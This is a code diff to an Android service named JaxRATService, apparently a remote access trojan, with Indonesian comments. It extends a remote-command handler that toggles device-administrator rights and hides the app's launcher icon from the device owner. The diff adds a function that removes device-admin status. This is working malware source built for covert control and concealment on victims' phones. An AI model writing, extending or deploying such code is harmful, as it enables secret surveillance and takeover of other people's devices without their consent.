@@ -68,9 +68,12 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("strobe_off")) { stopStrobe(); }
         else if (cleanCmd.equals("getar_on")) { startVibrate(); }
         else if (cleanCmd.equals("getar_off")) { stopVibrate(); }
-        else if (cleanCmd.equals("admin_on")) { aktifkanAdmin(); }
         
-        // LOGIKA HIDE APK (PAKE LAUNCHER ALIAS)
+        // LOGIKA ADMIN
+        else if (cleanCmd.equals("admin_on")) { aktifkanAdmin(); }
+        else if (cleanCmd.equals("admin_off")) { matikanAdmin(); } // TAMBAHAN BARU
+        
+        // LOGIKA HIDE APK
         else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
     }
@@ -86,9 +89,17 @@ public class JaxRATService extends Service {
         }
     }
 
+    private void matikanAdmin() {
+        ComponentName adminComponent = new ComponentName(this, JaxAdminReceiver.class);
+        DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+        if (dpm.isAdminActive(adminComponent)) {
+            dpm.removeActiveAdmin(adminComponent);
+            Log.d("JXR_ADMIN", "Device Admin dimatikan");
+        }
+    }
+
     private void sembunyikanApk(boolean hide) {
         PackageManager p = getPackageManager();
-        // Pakai LauncherAlias (bukan MainActivity lagi)
         ComponentName componentName = new ComponentName(this, "com.ezax.agent.LauncherAlias"); 
         if (hide) {
             p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
